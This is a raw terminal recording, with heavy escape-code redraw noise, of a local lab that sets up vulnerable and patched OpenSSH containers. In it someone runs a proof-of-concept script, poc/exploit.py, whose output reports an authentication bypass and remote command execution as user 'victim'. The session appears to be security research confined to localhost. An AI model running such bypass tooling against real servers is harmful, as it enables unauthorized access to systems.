4s[19;21H[38;5;10;49mss[19;24H[39;49m [38;5;6;49m-F[39;49m /dev/null \^J [38;5;6;49m-o[39;49m HostKeyAlgorithms=ssh-ed25519[19;75H\^J[19;79H[38;5;6;49m-o[19;82H[39;49mUserKnownHostsFil…berOfPasswordPrompts=1[19;123H\^J[19;127H[38;5;6;49m-o[19;130H[39;49mConnectTimeout=15[19;148H\^J[19;152H[38;5;6;49m-p[19;155H[39;49m2223[19;160Hdonor@127.0.0.1[19;176Hid[20;5H[38;5;2;49m [20;7H7[20;14H[38;5;4;49m2[20;21H[1m[38;5;1;49mecho "SSH exit code: $?"[22m[39;49m                                                                   [21;5H[38;5;2;49m33[21;8Hm[21;13H[38;5;4;49m 1m[21;62H[39;49mlogs[21;67H\^J [38;5;6;49m--no-color[21;82H--timestamps[21;95H--tail=40[21;105H[39;49mpatched[22;8H[38;5;2;49m0[22;13H[38;5;4;49m54[22;21H[38;5;10;49mdocker[22;28H[38;5;6;49m--context[22;38H[39;49mlima-ssh[22;47Hle-x86 c[22;56Hmpose exec vulnerable sh [22;82H                                        [22;123H   [22;127H  [22;130H                 [22;148H   [22;152H  [22;155H    [22;160H               [22;176H  [23;2H [23;5H[38;5;2;49m  22s[39;49m [38;5;4;49m  29s ago[23;21H[38;5;10;49mssh[23;25H[38;5;6;49m-F[23;28H[39;49m/dev/null[23;38H\^J[23;42H[38;5;6;49m-o[23;45H[39;49mHostKeyAlgorithms=ssh-ed25519[23;75H\^J[23;79H[38;5;6;49m-o[23;82H[39;49mUserKnownHostsFil…berOfPasswordPrompts=1[23;123H\^J[23;127H[38;5;6;49m-o[23;130H[39;49mConnectTimeout=15[23;148H\^J[23;152H[38;5;6;49m-p[23;155H[39;49m2222[23;160Hdonor@127.0.0.1[23;176Hid[24;2H[     GLOBAL     ]                                                                                                                                                              [25;2H[38;5;8;49mecho "SSH exit cod[25;21H: $?" [25;28H         [25;38H       [39m[49m[59m[0m[?25h[24;21H[39m[49m[59m[0m[?25h[24;21H[22;14H[38;5;4;49m5[23;13H30[39m[49m[59m[0m[?25h[24;21H[39m[49m[59m[0m[?25h[24;21H[39m[49m[59m[0m[?25h[24;21H[39m[49m[59m[0m[?25h[24;21H[22;14H[38;5;4;49m6[23;14H1[39m[49m[59m[0m[?25h[24;21H[<1u[?1049l[?1006l[?1015l[?1003l[?1002l[?1000l[?2004l[A[A[A[0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:01 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hecho "SSH exit code: $?"[24D[32me[32mc[32mh[32mo[39m [33m"[33mS[33mS[33mH[33m [33me[33mx[33mi[33mt[33m [33mc[33mo[33md[33me[33m:[33m [36m$[36m?[39m[33m"[39m[?2004l
+SSH exit code: 0
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:01 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h
+[?1049h[?1000h[?1002h[?1003h[?1015h[?1006h[?2004h[>13u[1;2H[1mAtuin v18.23.0[1;37H[22m[38;5;8;49m                         [1m<esc>[22m: exit, [1m<tab>[22m: edit, [1m<enter>[22m: run, [1m<ctrl-o>[22m: inspect                                                           [2;3H[1m[38;5;15;49mSearch[2;10H[22m[39;49m│[2;12HInspect[25;2H[[25;8HGLOBAL[25;19H][39m[49m[59m[0m[?25h[25;21H[3;5H[38;5;2;49m   3m[3;11H[38;5;4;49m  53m ago[3;21H[38;5;10;49mbrew[3;26H[39;49minstall[3;34Hlima[3;39Hqemu[3;44Hlima-additional-guestagents[4;5H[38;5;2;49m   8m[4;11H[38;5;4;49m  47m ago[4;21H[38;5;10;49mlimactl[4;29H[39;49mstart[4;35H\^J[4;39H[38;5;6;49m--name=sshole-x86[4;57H[39;49m\^J[4;61H[38;5;6;49m--vm-type=qemu[4;76H[39;49m\^J[4;80H[38;5;6;49m--arch=x86_64[4;94H[39;49m\^J[4;98H[38;5;6;49m--cpus=2[4;107H[39;49m\^J[4;111H[38;5;6;49m--memory=4[4;122H[39;49m\^J[4;126H[38;5;6;49m--disk=30[4;136H[39;49m\^J[4;140Htemplate:docker[5;5H[38;5;2;49m123ms[5;11H[38;5;4;49m  33m ago[5;21H[38;5;10;49mlimactl[5;29H[39;49mlist^J[6;5H[38;5;2;49m501ms[6;11H[38;5;4;49m  32m ago[6;21H[38;5;10;49mlimactl[6;29H[39;49mshell[6;35Hsshole-x86[6;46Huname[6;52H[38;5;6;49m-m[7;5H[38;5;2;49m   2s[7;11H[38;5;4;49m  32m ago[7;21H[38;5;10;49mlimactl[7;29H[39;49mshell[7;35Hsshole-x86[7;46Hdocker[7;53Hinfo[7;58H\^J[7;62H[38;5;6;49m--format[7;71H[38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[8;5H[38;5;2;49m   1s[8;11H[38;5;4;49m  29m ago[8;21H[38;5;10;49mlimactl[8;29H[39;49mdelete[8;36H\^J[8;40Hlabenv-arm64[8;53H\^J[8;57Hlabenv-arm64-clean[8;76H\^J[8;80Hlabenv-arm64-old[8;97H\^J[8;101Hlabenv-x86[9;5H[38;5;2;49m130ms[9;11H[38;5;4;49m  27m ago[9;21H[38;5;10;49mgit[9;25H[39;49mswitch[9;32H[38;5;6;49m-c[9;35H[39;49msecurity-analysis[10;5H[38;5;2;49m147ms[10;11H[38;5;4;49m  27m ago[10;21H[38;5;10;49mdocker[10;28H[39;49mcontext[10;36Hcreate[10;43Hlima-sshole-x86[10;59H[38;5;6;49m--docker[10;68H[38;5;3;49m"host=unix:///Users/rom.m.ivanov/.lima/sshole-x86/sock/docker.sock"[11;5H[38;5;2;49m565ms[11;11H[38;5;4;49m  27m ago[11;21H[38;5;10;49mdocker[11;28H[38;5;6;49m--context[11;38H[39;49mlima-sshole-x86[11;54Hinfo[11;59H\^J[11;63H[38;5;6;49m--format[11;72H[38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[12;5H[38;5;2;49m  46s[12;11H[38;5;4;49m  26m ago[12;21H[38;5;10;49mdocker[12;28H[38;5;6;49m--context[12;38H[39;49mlima-sshole-x86[12;54Hcompose[12;62Hup[12;65H[38;5;6;49m-d[12;68H--build[13;5H[38;5;2;49m443ms[13;11H[38;5;4;49m  25m ago[13;21H[38;5;10;49m^Jdocker[13;30H[38;5;6;49m--context[13;40H[39;49mlima-sshole-x86[13;56Hcompose[13;64Hps[13;67H[38;5;6;49m-a[14;3H[39;49m9[14;5H[38;5;2;49m 79ms[14;11H[38;5;4;49m  12m ago[14;21H[38;5;10;49mmkdir[14;27H[38;5;6;49m-p[14;30H[39;49mevidence/security-analysis[15;3H8[15;5H[38;5;2;49m   0s[15;11H[38;5;4;49m  11m ago[15;21H[38;5;10;49mscript[15;28H[38;5;6;49m-q[15;31H[38;5;3;49m"evidence/security-analysis/inspection-[39;49m$([38;5;10;49mdate[38;5;3;49m [38;5;6;49m-u[38;5;3;49m +%Y%m%dT%H%M%SZ[39;49m)[38;5;3;49m.txt"[16;3H[39;49m7[16;5H[38;5;2;49m 43ms[16;11H[38;5;4;49m  11m ago[16;21H[38;5;10;49mdate[16;26H[38;5;6;49m-u[17;3H[39;49m6[17;5H[38;5;2;49m330ms[17;11H[38;5;4;49m  11m ago[17;21H[38;5;10;49mdocker[17;28H[38;5;6;49m--context[17;38H[39;49mlima-sshole-x86[17;54Hcompose[17;62Hps[17;65H[38;5;6;49m-a[18;3H[39;49m5[18;5H[38;5;2;49m   5m[18;11H[38;5;4;49m   9m ago[18;21H[38;5;10;49mdocker[18;28H[38;5;6;49m--context[18;38H[39;49mlima-sshole-x86[18;54Hcompose[18;62Hexec[18;67Hpatched[18;75Hsh[19;3H4[19;5H[38;5;1;49m   4s[19;11H[38;5;4;49m   2m ago[19;21H[38;5;10;49mssh[19;25H[38;5;6;49m-F[19;28H[39;49m/dev/null[19;38H\^J[19;42H[38;5;6;49m-o[19;45H[39;49mHostKeyAlgorithms=ssh-ed25519[19;75H\^J[19;79H[38;5;6;49m-o[19;82H[39;49mUserKnownHostsFil…berOfPasswordPrompts=1[19;123H\^J[19;127H[38;5;6;49m-o[19;130H[39;49mConnectTimeout=15[19;148H\^J[19;152H[38;5;6;49m-p[19;155H[39;49m2223[19;160Hdonor@127.0.0.1[19;176Hid[20;3H3[20;5H[38;5;2;49m332ms[20;11H[38;5;4;49m   1m ago[20;21H[38;5;10;49mdocker[20;28H[38;5;6;49m--context[20;38H[39;49mlima-sshole-x86[20;54Hcompose[20;62Hlogs[20;67H\^J[20;71H[38;5;6;49m--no-color[20;82H--timestamps[20;95H--tail=40[20;105H[39;49mpatched[21;3H2[21;5H[38;5;2;49m  20s[21;11H[38;5;4;49m  57s ago[21;21H[38;5;10;49mdocker[21;28H[38;5;6;49m--context[21;38H[39;49mlima-sshole-x86[21;54Hcompose[21;62Hexec[21;67Hvulnerable[21;78Hsh[22;3H1[22;5H[38;5;2;49m  22s[22;11H[38;5;4;49m  32s ago[22;21H[38;5;10;49mssh[22;25H[38;5;6;49m-F[22;28H[39;49m/dev/null[22;38H\^J[22;42H[38;5;6;49m-o[22;45H[39;49mHostKeyAlgorithms=ssh-ed25519[22;75H\^J[22;79H[38;5;6;49m-o[22;82H[39;49mUserKnownHostsFil…berOfPasswordPrompts=1[22;123H\^J[22;127H[38;5;6;49m-o[22;130H[39;49mConnectTimeout=15[22;148H\^J[22;152H[38;5;6;49m-p[22;155H[39;49m2222[22;160Hdonor@127.0.0.1[22;176Hid[23;3H>[23;5H[38;5;2;49m 22ms[23;11H[38;5;4;49m772ms ago[23;21H[1m[38;5;1;49mecho "SSH exit code: $?"[24;2H[22m[39;49m[[24;8HGLOBAL[24;19H][25;2H[38;5;8;49mecho "SSH exit code: $?"                                                                                                                                                        [39m[49m[59m[0m[?25h[24;21H[1;2H[1m[38;5;1;49mAtuin v18.23.0 - UPDATE[23;13H[22m[38;5;4;49m3[39m[49m[59m[0m[?25h[24;21H[1;159H[38;5;8;49mhistory[1;167Hcount:[1;174H2154[23;13H[38;5;4;49m4[39m[49m[59m[0m[?25h[24;21H[23;11H[38;5;4;49m   1[39m[49m[59m[0m[?25h[24;21H[3;5H[38;5;2;49m501ms[3;13H[38;5;4;49m32[3;21H[38;5;10;49mlimactl[39;49m she[3;33Hl sshol[3;41H-x86 uname [38;5;6;49m-m[39;49m                 [4;8H[38;5;2;49m2s[4;13H[38;5;4;49m32[4;30H[39;49mhell[4;35Hsshole-x86 docker info \^J [4;63H[38;5;6;49m-format[39;49m [38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[39;49m   [4;122H   [4;126H         [4;136H   [4;140H               [5;5H[38;5;2;49m   1[5;13H[38;5;4;49m29[5;29H[39;49mdelete[5;36H\^J[5;40Hlabenv-arm64[5;53H\^J[5;57Hlabenv-arm64-clean[5;76H\^J[5;80Hlabenv-arm64-old[5;97H\^J[5;101Hlabenv-x86[6;5H[38;5;2;49m130[6;13H[38;5;4;49m27[6;21H[38;5;10;49mg[6;23Ht[39;49m switc[6;31H [38;5;6;49m-c[6;36H[39;49mecurity-analysis  [7;5H[38;5;2;49m147m[7;13H[38;5;4;49m27[7;21H[38;5;10;49mdocker[39;49m context create lima-sshole-x86 [38;5;6;49m--docke[7;67H[39;49m [38;5;3;49m"host=unix:///Users/[7;89Hom.m.ivanov/.lima/sshole-x86/sock/docker.sock"[8;5H[38;5;2;49m565m[8;14H[38;5;4;49m7[8;21H[38;5;10;49mdocker[39;49m [38;5;6;49m--context[39;49m lim[8;42H-sshole-x86 info \^J [38;5;6;49m--format[39;49m [38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[9;5H[38;5;2;49m  46[9;14H[38;5;4;49m6[9;21H[38;5;10;49mdocker[39;49m [38;5;6;49m--context[39;49m lima-ssho[9;48He-x86[9;54Hcompose[9;62Hup[9;65H[38;5;6;49m-d[9;68H--build[10;3H[39;49m9[10;5H[38;5;2;49m4[10;7H3[10;14H[38;5;4;49m5[10;21H[38;5;10;49m^Jdocker[39;49m [38;5;6;49m--context[39;49m lima-sshole-x86 compose ps [38;5;6;49m-a[39;49m                                                                  [11;3H8[11;5H[38;5;2;49m 79[11;13H[38;5;4;49m12[11;21H[38;5;10;49mmkdir[39;49m [38;5;6;49m-p[39;49m evidence/security-analys[11;55Hs  [11;59H   [11;63H        [11;72H                                               [12;3H7[12;7H[38;5;2;49m 0[12;13H[38;5;4;49m11[12;21H[38;5;10;49mscript[12;29H[38;5;6;49mq[39;49m [38;5;3;49m"evidence/security-analysis/inspection-[39;49m$([38;5;10;49mdate[38;5;3;49m [38;5;6;49m-u[38;5;3;49m +%Y%m%dT%H%M%SZ[39;49m)[38;5;3;49m.txt"[13;3H[39;49m6[13;5H[38;5;2;49m [13;13H[38;5;4;49m11[13;21H[38;5;10;49mdate[39;49m [38;5;6;49m-u[39;49m [13;30H         [13;40H               [13;56H       [13;64H  [13;67H  [14;3H5[14;5H[38;5;2;49m330[14;14H[38;5;4;49m1[14;21H[38;5;10;49mdocker[39;49m [38;5;6;49m--context[39;49m lima-sshole-x86 compose[14;62Hps[14;65H[38;5;6;49m-a[15;3H[39;49m4[15;8H[38;5;2;49m5m[15;13H[38;5;4;49m 9[15;21H[38;5;10;49mdocker[15;29H[38;5;6;49m-context[39;49m lima-sshole-x86 compose exec patched sh                        [16;3H3[16;5H[38;5;1;49m   4s[16;13H[38;5;4;49m 2[16;21H[38;5;10;49mssh[39;49m [38;5;6;49m-F[39;49m /dev/null[16;38H\^J[16;42H[38;5;6;49m-o[16;45H[39;49mHostKeyAlgorithms=ssh-ed25519[16;75H\^J[16;79H[38;5;6;49m-o[16;82H[39;49mUserKnownHostsFil…berOfPasswordPrompts=1[16;123H\^J[16;127H[38;5;6;49m-o[16;130H[39;49mConnectTimeout=15[16;148H\^J[16;152H[38;5;6;49m-p[16;155H[39;49m2223[16;160Hdonor@127.0.0.1[16;176Hid[17;3H2[17;7H[38;5;2;49m2[17;13H[38;5;4;49m [17;62H[39;49mlogs \^J[17;71H[38;5;6;49m--no-color[17;82H--timestamps[17;95H--tail=40[17;105H[39;49mpatched[18;3H1[18;7H[38;5;2;49m20s[18;13H[38;5;4;49m57s[18;67H[39;49mvulnerable[18;78Hsh[19;3H>[19;5H[38;5;2;49m  22s[19;13H[38;5;4;49m3[19;15Hs[19;21H[1m[38;5;1;49mssh -F /dev/null \^J -o HostKeyAlgorithms=ssh-ed25519 \^J -o UserKnownHostsFil…berOfPasswordPrompts=1 \^J -o ConnectTimeout=15 \^J -p 2222 donor@127.0.0.1 id[20;3H[22m[39;49m [20;5H[38;5;2;49m 2[20;15H[38;5;4;49ms[20;21H[38;5;10;49mecho[39;49m [38;5;3;49m"SSH exit code: [38;5;13;49m$?[38;5;3;49m"[39;49m        [20;54H       [20;62H    [20;67H   [20;71H          [20;82H            [20;95H         [20;105H       [21;2H[ [21;5H   GLOBAL     ][21;21H      [21;28H         [21;38H               [21;54H       [21;62H    [21;67H          [21;78H  [22;2H[38;5;8;49mssh -F /dev/null \                                                                                                                                                              [23;2H  -o HostKeyAlgorithms=ssh-ed25519 \                                                                                                                                            [24;2H  -o UserKnownHostsFile=evidence/security-analysis/known_hosts \                                                                                                                [25;2H  -[25;7HPreferredAuth[25;21Hntications=password[25;41H\[39m[49m[59m[0m[?25h[21;21H[19;14H[38;5;4;49m3[39m[49m[59m[0m[?25h[21;21H[18;14H[38;5;4;49m8[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[20;14H[38;5;4;49m2[39m[49m[59m[0m[?25h[21;21H[<1u[?1049l[?1006l[?1015l[?1003l[?1002l[?1000l[?2004l[A[A[A[0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:01 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hssh -F /dev/null \
+  -o HostKeyAlgorithms=ssh-ed25519 \[K
+  -o UserKnownHostsFile=evidence/security-analysis/known_hosts \[K
+  -o PreferredAuthentications=password \[K
+  -o NumberOfPasswordPrompts=1 \[K
+  -o ConnectTimeout=15 \[K
+  -p 2222 donor@127.0.0.1 id[K[6A[26D[32ms[32ms[32mh[39m[4C[4m/[4md[4me[4mv[4m/[4mn[4mu[4ml[4ml[24m[6B[10C[?2004l
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+donor@127.0.0.1's password: 
+donor@127.0.0.1: Permission denied (publickey,password,keyboard-interactive).
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:01 [0m[38;2;29;34;48m [0m
+[1;31m❯[0m [K[?2004hecho "SSH exit code: $?"[24D[32me[32mc[32mh[32mo[39m [33m"[33mS[33mS[33mH[33m [33me[33mx[33mi[33mt[33m [33mc[33mo[33md[33me[33m:[33m [36m$[36m?[39m[33m"[39m[?2004l
+SSH exit code: 255
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:02 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose logs \
+  --no-color --timestamps --tail=40 vulnerable[K[A[44D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[28C[4mv[4mu[4ml[4mn[4me[4mr[4ma[4mb[4ml[4me[24m[?2004l
+sshole-vulnerable  | 2026-12-15T22:35:39.125729447Z Server listening on 0.0.0.0 port 22.
+sshole-vulnerable  | 2026-12-15T22:35:39.126050445Z Server listening on :: port 22.
+sshole-vulnerable  | 2026-12-15T23:01:15.075422067Z Connection from 172.18.0.1 port 55552 on 172.18.0.3 port 22 rdomain ""
+sshole-vulnerable  | 2026-12-15T23:01:37.437987164Z Accepted password for donor from 172.18.0.1 port 55552 ssh2
+sshole-vulnerable  | 2026-12-15T23:01:37.455498080Z User child is on pid 30
+sshole-vulnerable  | 2026-12-15T23:01:37.516098788Z Starting session: command for donor from 172.18.0.1 port 55552 id 0
+sshole-vulnerable  | 2026-12-15T23:01:37.553440608Z Received disconnect from 172.18.0.1 port 55552:11: disconnected by user
+sshole-vulnerable  | 2026-12-15T23:01:37.553769607Z Disconnected from user donor 172.18.0.1 port 55552
+sshole-vulnerable  | 2026-12-15T23:01:49.201241407Z Connection from 172.18.0.1 port 47250 on 172.18.0.3 port 22 rdomain ""
+sshole-vulnerable  | 2026-12-15T23:01:57.231237661Z Failed password for donor from 172.18.0.1 port 47250 ssh2
+sshole-vulnerable  | 2026-12-15T23:01:57.248830576Z Connection closed by authenticating user donor 172.18.0.1 port 47250 [preauth]
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:02 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004he[4me[24m[4me[24m[90mcho "SSH exit code: $?"[39m[23D[24m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [39m [24Dpython3 -m venv .venv[21D[32mp[32my[32mt[32mh[32mo[32mn[32m3[39m[14C[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:04 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h.venv/bin/python -m pip install -r poc/requirements.txt[55D[32m.[32mv[32me[32mn[32mv[32m/[32mb[32mi[32mn[32m/[32mp[32my[32mt[32mh[32mo[32mn[39m[19C[4mp[4mo[4mc[4m/[4mr[4me[4mq[4mu[4mi[4mr[4me[4mm[4me[4mn[4mt[4ms[4m.[4mt[4mx[4mt[24m[?2004l
+Collecting paramiko>=3.4 (from -r poc/requirements.txt (line 1))
+  Downloading paramiko-5.1.0-py3-none-any.whl.metadata (3.8 kB)
+Collecting bcrypt>=3.2 (from paramiko>=3.4->-r poc/requirements.txt (line 1))
+  Downloading bcrypt-5.1.0-cp39-abi3-macosx_11_0_arm64.whl.metadata (6.2 kB)
+Collecting cryptography>=3.3 (from paramiko>=3.4->-r poc/requirements.txt (line 1))
+  Downloading cryptography-51.0.1-cp311-abi3-macosx_11_0_arm64.whl.metadata (4.5 kB)
+Collecting invoke>=2.0 (from paramiko>=3.4->-r poc/requirements.txt (line 1))
+  Downloading invoke-3.0.3-py3-none-any.whl.metadata (3.2 kB)
+Collecting pynacl>=1.5 (from paramiko>=3.4->-r poc/requirements.txt (line 1))
+  Downloading pynacl-1.6.2-cp38-abi3-macosx_10_10_universal2.whl.metadata (10.0 kB)
+Collecting cffi>=2.0.0 (from cryptography>=3.3->paramiko>=3.4->-r poc/requirements.txt (line 1))
+  Downloading cffi-2.1.1-cp313-cp313-macosx_11_0_arm64.whl.metadata (2.5 kB)
+Collecting pycparser (from cffi>=2.0.0->cryptography>=3.3->paramiko>=3.4->-r poc/requirements.txt (line 1))
+  Downloading pycparser-3.12-py3-none-any.whl.metadata (9.7 kB)
+Downloading paramiko-5.1.0-py3-none-any.whl (211 kB)
+Downloading bcrypt-5.1.0-cp39-abi3-macosx_11_0_arm64.whl (232 kB)
+Downloading cryptography-51.0.1-cp311-abi3-macosx_11_0_arm64.whl (4.0 MB)
+[?25l   [38;5;237m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━[0m [32m0.0/4.0 MB[0m [31m?[0m eta [36m-:--:--[0m[2K   [38;2;249;38;114m━━━━━━━━━━━━━━━━━━━━━━━━━━━━[0m[38;2;249;38;114m╸[0m[38;5;237m━━━━━━━━━━━[0m [32m2.9/4.0 MB[0m [31m18.2 MB/s[0m eta [36m0:00:01[0m[2K   [38;2;114;156;31m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━[0m [32m4.0/4.0 MB[0m [31m14.9 MB/s[0m eta [36m0:00:00[0m
+[?25hDownloading cffi-2.1.1-cp313-cp313-macosx_11_0_arm64.whl (184 kB)
+Downloading invoke-3.0.3-py3-none-any.whl (160 kB)
+Downloading pynacl-1.6.2-cp38-abi3-macosx_10_10_universal2.whl (388 kB)
+Downloading pycparser-3.12-py3-none-any.whl (62 kB)
+Installing collected packages: pycparser, invoke, bcrypt, cffi, pynacl, cryptography, paramiko
+[?25l[2K   [38;2;249;38;114m━━━━━[0m[38;2;249;38;114m╸[0m[38;5;237m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━[0m [32m1/7[0m [invoke][2K   [38;2;249;38;114m━━━━━━━━━━━━━━━━━━━━━━[0m[38;2;249;38;114m╸[0m[38;5;237m━━━━━━━━━━━━━━━━━[0m [32m4/7[0m [pynacl][2K   [38;2;249;38;114m━━━━━━━━━━━━━━━━━━━━━━━━━━━━[0m[38;2;249;38;114m╸[0m[38;5;237m━━━━━━━━━━━[0m [32m5/7[0m [cryptography][2K   [38;2;249;38;114m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━[0m[38;5;237m╺[0m[38;5;237m━━━━━[0m [32m6/7[0m [paramiko][2K   [38;2;114;156;31m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━[0m [32m7/7[0m [paramiko]
+[?25h[1A[2KSuccessfully installed bcrypt-5.1.0 cffi-2.1.1 cryptography-51.0.1 invoke-3.0.3 paramiko-5.1.0 pycparser-3.12 pynacl-1.6.2
+
+[1m[[0m[34;49mnotice[0m[1;39;49m][0m[39;49m A new release of pip is available: [0m[31;49m25.1.1[0m[39;49m -> [0m[32;49m26.3.1[0m
+[1m[[0m[34;49mnotice[0m[1;39;49m][0m[39;49m To update, run: [0m[32;49m/Users/rom.m.ivanov/Workflow/sshole-lab/.venv/bin/python -m pip install --upgrade pip[0m
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:04 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h.venv/bin/python -m pip freeze[30D[32m.[32mv[32me[32mn[32mv[32m/[32mb[32mi[32mn[32m/[32mp[32my[32mt[32mh[32mo[32mn[39m[14C[?2004l
+bcrypt==5.1.0
+cffi==2.1.1
+cryptography==51.0.1
+invoke==3.0.3
+paramiko==5.1.0
+pycparser==3.12
+PyNaCl==1.6.2
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:04 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdate -u[32md[32ma[32mt[32me[39m[3C[?2004l
+Tue Dec 15 23:04:49 UTC 2026
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:04 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h.venv/bin/python poc/exploit.py \
+  --host 127.0.0.1 \[K
+  --port 2222 \[K
+  --user victim \[K
+  --mode exploit \[K
+  --size 300 \[K
+  --cmd id \[K
+  --verbose[K[7A[9D[32m.[32mv[32me[32mn[32mv[32m/[32mb[32mi[32mn[32m/[32mp[32my[32mt[32mh[32mo[32mn[39m [4mp[4mo[4mc[4m/[4me[4mx[4mp[4ml[4mo[4mi[4mt[4m.[4mp[4my[24m[7B[22D[?2004l
+[*] target      : 127.0.0.1:2222 user=victim
+[*] payload     : 300B then 300B, one connection, cmd='id'
+    attempt 1 (len=300): rejected
+    attempt 2 (len=300): ACCEPTED
+[*] server      : SSH-2.0-OpenSSH_8.8
+[+] BYPASS SUCCESSFUL after 2 attempt(s)
+[+] remote output:
+uid=1001(victim) gid=1001(victim) groups=1001(victim)
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:04 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hecho "PoC exit code: $?"[24D[32me[32mc[32mh[32mo[39m [33m"[33mP[33mo[33mC[33m [33me[33mx[33mi[33mt[33m [33mc[33mo[33md[33me[33m:[33m [36m$[36m?[39m[33m"[39m[?2004l
+\PoC exit code: 0
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
